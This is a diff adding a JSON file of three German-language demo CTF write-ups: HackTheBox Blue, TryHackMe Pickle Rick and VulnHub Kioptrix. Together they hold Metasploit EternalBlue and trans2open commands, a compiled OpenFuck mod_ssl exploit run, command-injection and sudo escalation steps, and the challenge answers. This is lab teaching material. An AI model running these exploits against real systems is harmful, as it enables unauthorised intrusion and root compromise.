@@ -1,0 +1,37 @@
+{
+  "writeups": [
+    {
+      "id": "demo-htb-blue",
+      "title": "HackTheBox - Blue",
+      "platform": "HackTheBox",
+      "difficulty": "Easy",
+      "tags": ["Windows", "SMB", "EternalBlue", "MS17-010"],
+      "thumbnail": "🔵",
+      "created": "2024-01-15",
+      "theme": "matrix",
+      "writeup": "# HackTheBox - Blue\n\n## Zusammenfassung\nBlue ist eine einfache Windows-Maschine, die die berüchtigte EternalBlue (MS17-010) Schwachstelle demonstriert.\n\n## Reconnaissance\n\n### Port Scan\n```bash\nnmap -sS -sV -sC -p- 10.10.10.40\n```\n\n**Offene Ports:**\n- 135/tcp - msrpc\n- 139/tcp - netbios-ssn\n- 445/tcp - microsoft-ds (SMB)\n\n## Exploitation\n\n### MS17-010 EternalBlue\n```bash\nmsfconsole\nuse exploit/windows/smb/ms17_010_eternalblue\nset RHOSTS 10.10.10.40\nset LHOST tun0\nexploit\n```\n\n## Flags\n\n### User Flag\n```\nC:\\Users\\haris\\Desktop\\user.txt\n```\n\n### Root Flag\n```\nC:\\Users\\Administrator\\Desktop\\root.txt\n```\n\n## Lessons Learned\n- Immer nach bekannten CVEs für veraltete Dienste suchen\n- SMB ist ein häufiger Angriffsvektor bei Windows-Maschinen"
+    },
+    {
+      "id": "demo-thm-pickle-rick",
+      "title": "TryHackMe - Pickle Rick",
+      "platform": "TryHackMe",
+      "difficulty": "Easy",
+      "tags": ["Linux", "Web", "Command Injection", "Beginner"],
+      "thumbnail": "🥒",
+      "created": "2024-02-20",
+      "theme": "cyberpunk",
+      "writeup": "# TryHackMe - Pickle Rick\n\n## Übersicht\nEine Rick and Morty themed CTF-Challenge mit Web-Exploitation.\n\n## Reconnaissance\n\n### Web Enumeration\n```bash\ngobuster dir -u http://TARGET_IP -w /usr/share/wordlists/dirb/common.txt\n```\n\n**Gefundene Verzeichnisse:**\n- /assets\n- /login.php\n\n### Quellcode-Analyse\nIm HTML-Quellcode finden wir:\n```html\n<!-- Username: R1ckRul3s -->\n```\n\n### robots.txt\nEnthält das Passwort: `Wubbalubbadubdub`\n\n## Exploitation\n\n### Command Injection\nNach dem Login finden wir ein Command Panel.\n```bash\nls -la\ncat /home/rick/first_ingredient.txt\n```\n\n### Privilege Escalation\n```bash\nsudo -l\n# (ALL) NOPASSWD: ALL\nsudo cat /root/3rd.txt\n```\n\n## Flags\n1. What is the first ingredient Rick needs? → `mr. meeseek hair`\n2. Second ingredient? → `1 jerry tear`\n3. Third ingredient? → `fleeb juice`"
+    },
+    {
+      "id": "demo-vulnhub-kioptrix",
+      "title": "VulnHub - Kioptrix Level 1",
+      "platform": "VulnHub",
+      "difficulty": "Medium",
+      "tags": ["Linux", "SMB", "Apache", "Samba"],
+      "thumbnail": "🐧",
+      "created": "2024-03-10",
+      "theme": "tron",
+      "writeup": "# VulnHub - Kioptrix Level 1\n\n## Einführung\nKioptrix ist eine klassische Boot2Root-Maschine für Anfänger.\n\n## Reconnaissance\n\n### Nmap Scan\n```bash\nnmap -sS -sV -A 192.168.1.100\n```\n\n**Services:**\n- 22/tcp SSH\n- 80/tcp Apache httpd 1.3.20\n- 139/tcp Samba smbd\n- 443/tcp Apache mod_ssl 2.8.4\n\n## Vulnerability Analysis\n\n### Apache mod_ssl (OpenFuckV2)\n```bash\nsearchsploit mod_ssl 2.8\n```\n\n### Samba trans2open\n```bash\nmsf > use exploit/linux/samba/trans2open\n```\n\n## Exploitation\n\n### OpenFuck Exploit\n```bash\ngcc -o openfuck 764.c -lcrypto\n./openfuck 0x6b 192.168.1.100 443 -c 40\n```\n\n## Root Access\nBeide Exploits geben direkten Root-Zugang!\n\n## Lessons Learned\n- Veraltete Software ist ein großes Sicherheitsrisiko\n- Mehrere Exploits können zum gleichen Ziel führen"
+    }
+  ]
+}
